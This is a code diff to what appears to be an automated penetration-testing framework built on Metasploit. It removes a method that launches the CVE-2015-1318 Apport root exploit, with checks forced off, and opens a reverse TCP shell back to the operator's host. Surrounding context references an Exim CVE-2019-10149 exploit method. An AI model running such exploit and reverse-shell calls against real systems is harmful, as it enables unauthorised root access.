@@ -136,24 +136,6 @@ class MsfModuleMixin:
 
         return self.get_session_id(result, rhost)
 
-    def privesc_apport(self, rhost: str, session_id: Any) -> str | None:
-        # CVE-2015-1318: a flaw in Apport's crash-forwarding, which failed to
-        # enter the crashing process's namespaces before reading its crash
-        # report, letting a local user coerce it into executing code as root. It
-        # affects the Apport that Ubuntu 14.04 shipped (2.14.1-0ubuntu3, before
-        # the 2.14.1-0ubuntu3.7 fix in USN-2574-1). The host is exploitable
-        # purely because this outdated Apport is installed, not because of any
-        # misconfiguration.
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'linux/local/apport_abrt_chroot_priv_esc',
-                        module_params = {'SESSION': session_id, 'AutoCheck': False, 'ForceExploit': True},
-                        payload_name = 'linux/x64/shell/reverse_tcp',
-                        payload_params = {'LHOST': self.lhost, 'LPORT': 8181},
-                )
-
-        return self.get_session_id(result, rhost)
-
     def privesc_exim_deliver_message(self, rhost: str, session_id: Any) -> str | None:
         # CVE-2019-10149: Exim 4.87-4.91 deliver_message() does not validate
         # recipient addresses before ${run{}} expansion during local delivery,
